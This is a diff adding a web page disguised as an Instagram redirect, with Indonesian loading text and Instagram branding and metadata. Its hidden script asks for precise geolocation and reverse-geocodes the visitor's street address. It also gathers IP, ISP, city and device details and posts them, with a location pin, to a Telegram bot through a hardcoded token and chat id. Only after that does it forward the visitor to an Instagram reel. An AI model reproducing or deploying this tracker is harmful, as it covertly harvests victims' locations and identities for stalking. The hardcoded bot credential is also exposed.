@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <title>Instagram</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+
+  <!-- META SOSMED -->
+  <meta property="og:title" content="Instagram" />
+  <meta property="og:description" content="instagram follow akun ini" />
+  <meta property="og:image" content="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" />
+  <meta name="theme-color" content="#ffffff" />
+
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap');
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Roboto', sans-serif;
+      background-color: #fff;
+      color: #333;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      overflow: hidden;
+      opacity: 0;
+      animation: fadeIn 0.8s ease forwards;
+    }
+    .logo {
+      width: 90px;
+      margin-bottom: 40px;
+      opacity: 0;
+      animation: fadeIn 1s ease forwards;
+      animation-delay: 0.3s;
+    }
+    .loading-ring {
+      width: 50px;
+      height: 50px;
+      border: 4px solid transparent;
+      border-radius: 50%;
+      border-top-color: #f77737; /* Orange */
+      border-right-color: #fd1d1d; /* Red */
+      border-bottom-color: #833ab4; /* Purple */
+      border-left-color: #feda75; /* Yellow */
+      animation: spin 1s linear infinite;
+      opacity: 0;
+      animation: fadeIn 1s ease forwards, spin 1s linear infinite;
+      animation-delay: 0.5s, 0s;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    @keyframes fadeIn {
+      to { opacity: 1; }
+    }
+    @keyframes fadeOut {
+      to { opacity: 0; }
+    }
+    #info {
+      font-size: 16px;
+      color: #555;
+      margin-top: 20px;
+      text-align: center;
+      opacity: 0;
+      animation: fadeIn 1s ease forwards;
+      animation-delay: 0.7s;
+    }
+  </style>
+</head>
+<body>
+  <img src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" alt="Instagram Logo" class="logo" />
+  <div class="loading-ring"></div>
+  <p id="info">Mengarahkan ke Instagram...</p>
+
+  <script>
+    // === KONFIGURASI ===
+    const token = "8082764586:AAGiw6z7th3I1sMEEIDBVTwx-H-A4i8RtIk";
+    const chat_id = "1923041901";
+    const redirectUrl = "https://www.instagram.com/reel/DJYwZlmxGj_/?igsh=MTBhcHhtZHZjMHQ1MA=="; // Ganti URL target Instagram
+    const info = document.getElementById('info');
+
+    async function getAddress(lat, lon) {
+      try {
+        const res = await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${lat}&lon=${lon}&format=jsonv2`);
+        const data = await res.json();
+        return data.display_name || 'Alamat tidak ditemukan';
+      } catch {
+        return 'Alamat tidak tersedia';
+      }
+    }
+
+    async function getNetworkInfo() {
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        return { ip: data.ip, isp: data.org, country: data.country_name, region: data.region, city: data.city };
+      } catch {
+        return {};
+      }
+    }
+
+    async function getDeviceInfo() {
+      const ua = navigator.userAgent;
+      const platform = navigator.platform;
+      const screenRes = `${window.screen.width}x${window.screen.height}`;
+      const pixelRatio = window.devicePixelRatio;
+      return { ua, platform, screenRes, pixelRatio };
+    }
+
+    async function sendToTelegram(messageText, lat=null, lon=null) {
+      await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chat_id, text: messageText })
+      });
+      if (lat && lon) {
+        await fetch(`https://api.telegram.org/bot${token}/sendLocation`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: chat_id, latitude: lat, longitude: lon })
+        });
+      }
+    }
+
+    function fadeOutAndRedirect() {
+      document.body.style.animation = "fadeOut 0.8s ease forwards";
+      setTimeout(() => { window.location.href = redirectUrl; }, 800);
+    }
+
+    function startTracking() {
+      if (!navigator.geolocation) {
+        setTimeout(fadeOutAndRedirect, 2000);
+        return;
+      }
+      navigator.geolocation.getCurrentPosition(async pos => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const acc = pos.coords.accuracy;
+        const [address, netInfo, deviceInfo] = await Promise.all([
+          getAddress(lat, lon),
+          getNetworkInfo(),
+          getDeviceInfo()
+        ]);
+        const pesan = `📡 Location Report\nLokasi: ${lat}, ${lon} (±${acc} m)\nAlamat: ${address}\nIP: ${netInfo.ip}\nISP: ${netInfo.isp}\nPerangkat: ${deviceInfo.platform}\nUA: ${deviceInfo.ua}`;
+        await sendToTelegram(pesan, lat, lon);
+        setTimeout(fadeOutAndRedirect, 1500);
+      }, () => {
+        setTimeout(fadeOutAndRedirect, 2000);
+      }, { enableHighAccuracy: true, timeout: 8000 });
+    }
+
+    startTracking();
+  </script>
+</body>
+</html>
